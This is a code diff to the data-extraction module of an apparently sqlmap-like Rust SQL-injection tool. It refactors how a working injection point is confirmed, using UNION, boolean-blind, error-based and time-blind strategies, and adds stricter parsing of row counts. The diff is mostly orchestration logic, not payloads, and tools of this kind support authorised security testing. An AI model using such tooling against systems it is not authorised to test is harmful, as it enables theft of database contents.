@@ -15,8 +15,8 @@
 //! [`establish`] confirms which strategy works against the target and returns a
 //! [`Retriever`]; the enumeration layer then issues high-level reads against it.
 
-use crate::detect::{Baseline, DetectCtx};
-use crate::model::Parameter;
+use crate::detect::{place_in_scope, Baseline, DetectCtx};
+use crate::model::{InjectionPoint, Parameter};
 use anyhow::{anyhow, Result};
 use rsmap_http::{PageSignature, Response};
 use rsmap_payloads::{
@@ -32,6 +32,8 @@ const MARK_PRE_HEX: &str = "0x715172536d70";
 /// Largest string length the blind engine will read (bounds request count).
 const MAX_BLIND_LEN: usize = 4096;
 /// Upper bound of the character-code search (covers ASCII + Latin-1).
+/// shortcut: Latin-1 only; multibyte/UTF-8 values read wrong. Upgrade when
+/// extracting non-Latin-1 data (widen the search and decode per-codepoint).
 const MAX_CHAR_CODE: u32 = 255;
 
 /// How a confirmed point yields data.
@@ -91,10 +93,21 @@ impl<'a> Retriever<'a> {
         }
     }
 
-    /// Read a value expected to be a non-negative integer (row counts).
+    /// Read a value expected to be a non-negative integer (row counts). A NULL
+    /// or empty read is a genuine zero; a non-empty value that is not a number
+    /// means the channel returned garbage, which is surfaced as an error rather
+    /// than masked as "0 rows".
     pub async fn retrieve_count(&self, expr: &str) -> Result<usize> {
         match self.retrieve_string(expr).await? {
-            Some(s) => Ok(s.trim().parse::<usize>().unwrap_or(0)),
+            Some(s) => {
+                let t = s.trim();
+                if t.is_empty() {
+                    Ok(0)
+                } else {
+                    t.parse::<usize>()
+                        .map_err(|_| anyhow!("expected a numeric count but read {t:?}"))
+                }
+            }
             None => Ok(0),
         }
     }
@@ -251,85 +264,123 @@ fn slice_error_value(body: &str) -> Option<String> {
 }
 
 /// Confirm a working extraction strategy against the target and build a
-/// [`Retriever`]. Strategies are tried in read-speed order, restricted to the
-/// techniques the context enables. Returns `None` if none can be established.
-pub async fn establish<'a>(ctx: &'a DetectCtx) -> Result<Option<Retriever<'a>>> {
+/// [`Retriever`]. When `hint` names a point detection already confirmed, that
+/// point is re-confirmed first, skipping the full parameter/boundary scan;
+/// otherwise every in-scope parameter and boundary is tried. Returns `None` if
+/// none can be established.
+pub async fn establish<'a>(
+    ctx: &'a DetectCtx,
+    hint: Option<&InjectionPoint>,
+) -> Result<Option<Retriever<'a>>> {
     let baseline = Baseline::capture(ctx).await?;
-    let wants = |t: Technique| ctx.techniques.contains(&t);
 
-    for param in ctx.target.params.iter() {
-        for boundary in default_boundaries() {
-            // DBMS for this point (forced, passive, or active MySQL probe);
-            // default to MySQL for the blind dialect when unknown.
-            let dbms = crate::fingerprint::detect_dbms(ctx, param, boundary, &baseline)
-                .await?
-                .or(ctx.forced_dbms)
-                .unwrap_or(Dbms::MySql);
-            let dialect = Dialect::for_dbms(dbms);
-
-            // 1) UNION.
-            if wants(Technique::Union) {
-                if let Some((cols, pos)) = find_union(ctx, param, boundary).await? {
-                    return Ok(Some(Retriever {
-                        ctx,
-                        param: param.clone(),
-                        boundary,
-                        strategy: Strategy::Union { cols, pos },
-                        dialect,
-                        dbms,
-                    }));
-                }
-            }
-
-            // 2) Boolean-blind (preferred over error for reliable full reads).
-            if wants(Technique::BooleanBlind) {
-                if let Some((true_sig, false_sig)) =
-                    confirm_boolean(ctx, param, boundary, &baseline).await?
-                {
-                    return Ok(Some(Retriever {
-                        ctx,
-                        param: param.clone(),
-                        boundary,
-                        strategy: Strategy::Boolean {
-                            true_sig,
-                            false_sig,
-                        },
-                        dialect,
-                        dbms,
-                    }));
-                }
-            }
-
-            // 3) Error-based (MySQL).
-            if wants(Technique::Error)
-                && dbms == Dbms::MySql
-                && confirm_error(ctx, param, boundary, &baseline).await?
-            {
-                return Ok(Some(Retriever {
-                    ctx,
-                    param: param.clone(),
-                    boundary,
-                    strategy: Strategy::ErrorBased,
-                    dialect,
-                    dbms,
-                }));
-            }
-
-            // 4) Time-blind.
-            if wants(Technique::TimeBlind) {
-                if let Some(threshold_ms) = confirm_time(ctx, param, boundary, &baseline).await? {
-                    return Ok(Some(Retriever {
-                        ctx,
-                        param: param.clone(),
-                        boundary,
-                        strategy: Strategy::Time { threshold_ms },
-                        dialect,
-                        dbms,
-                    }));
-                }
+    // Fast path: re-confirm the point detection already found.
+    if let Some(ip) = hint {
+        if let (Some(param), Some(boundary)) = (
+            ctx.target
+                .params
+                .iter()
+                .find(|p| p.place == ip.place && p.name == ip.parameter),
+            default_boundaries().iter().find(|b| b.label == ip.boundary),
+        ) {
+            if let Some(r) = try_point(ctx, param, boundary, &baseline).await? {
+                return Ok(Some(r));
             }
         }
     }
+
+    // Full scan, restricted to parameters in scope for the configured level
+    // (matching detection, so enumeration never probes a place detection skips).
+    for param in ctx
+        .target
+        .params
+        .iter()
+        .filter(|p| place_in_scope(p.place, ctx.level))
+    {
+        for boundary in default_boundaries() {
+            if let Some(r) = try_point(ctx, param, boundary, &baseline).await? {
+                return Ok(Some(r));
+            }
+        }
+    }
+    Ok(None)
+}
+
+/// Try to establish a retriever at one (param, boundary), in read-speed order
+/// (UNION, boolean, error, time), limited to the techniques the context enables.
+async fn try_point<'a>(
+    ctx: &'a DetectCtx,
+    param: &Parameter,
+    boundary: &'static Boundary,
+    baseline: &Baseline,
+) -> Result<Option<Retriever<'a>>> {
+    let wants = |t: Technique| ctx.techniques.contains(&t);
+
+    // DBMS for this point (forced, passive, or active MySQL probe);
+    // default to MySQL for the blind dialect when unknown.
+    let dbms = crate::fingerprint::detect_dbms(ctx, param, boundary, baseline)
+        .await?
+        .or(ctx.forced_dbms)
+        .unwrap_or(Dbms::MySql);
+    let dialect = Dialect::for_dbms(dbms);
+
+    if wants(Technique::Union) {
+        if let Some((cols, pos)) = find_union(ctx, param, boundary).await? {
+            return Ok(Some(Retriever {
+                ctx,
+                param: param.clone(),
+                boundary,
+                strategy: Strategy::Union { cols, pos },
+                dialect,
+                dbms,
+            }));
+        }
+    }
+
+    if wants(Technique::BooleanBlind) {
+        if let Some((true_sig, false_sig)) = confirm_boolean(ctx, param, boundary, baseline).await?
+        {
+            return Ok(Some(Retriever {
+                ctx,
+                param: param.clone(),
+                boundary,
+                strategy: Strategy::Boolean {
+                    true_sig,
+                    false_sig,
+                },
+                dialect,
+                dbms,
+            }));
+        }
+    }
+
+    if wants(Technique::Error)
+        && dbms == Dbms::MySql
+        && confirm_error(ctx, param, boundary, baseline).await?
+    {
+        return Ok(Some(Retriever {
+            ctx,
+            param: param.clone(),
+            boundary,
+            strategy: Strategy::ErrorBased,
+            dialect,
+            dbms,
+        }));
+    }
+
+    if wants(Technique::TimeBlind) {
+        if let Some(threshold_ms) = confirm_time(ctx, param, boundary, baseline).await? {
+            return Ok(Some(Retriever {
+                ctx,
+                param: param.clone(),
+                boundary,
+                strategy: Strategy::Time { threshold_ms },
+                dialect,
+                dbms,
+            }));
+        }
+    }
+
     Ok(None)
 }
 
